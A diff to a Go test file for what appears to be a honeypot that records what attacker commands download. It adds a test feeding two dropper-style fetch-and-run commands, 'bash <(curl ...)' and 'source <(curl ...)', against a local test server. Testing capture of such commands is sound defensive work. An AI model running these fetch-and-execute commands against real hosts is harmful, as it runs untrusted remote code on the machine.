@@ -5,6 +5,7 @@ import (
 	"context"
 	"io"
 	"net"
+	"slices"
 	"strings"
 	"sync"
 	"syscall"
@@ -324,6 +325,21 @@ func TestCurlPipeCaptured(t *testing.T) {
 		}
 	}
 	t.Errorf("samples = %+v, want the page curl wrote to stdout", *samples)
+}
+
+// TestSubstitutedScriptCaptured runs scripts the way droppers that want to
+// keep the terminal do.
+func TestSubstitutedScriptCaptured(t *testing.T) {
+	for _, cmd := range []string{
+		"bash <(curl -s http://localhost:3000/)",
+		"source <(curl -s http://localhost:3000/)",
+	} {
+		h, samples := newNetcatDeck(t, nil)
+		execNC(t, h, cmd)
+		if !slices.ContainsFunc(*samples, func(s sample) bool { return s.url == "http://localhost:3000/" && len(s.data) > 32 }) {
+			t.Errorf("%s: samples = %+v, want the page curl wrote", cmd, *samples)
+		}
+	}
 }
 
 type failingDialer struct {
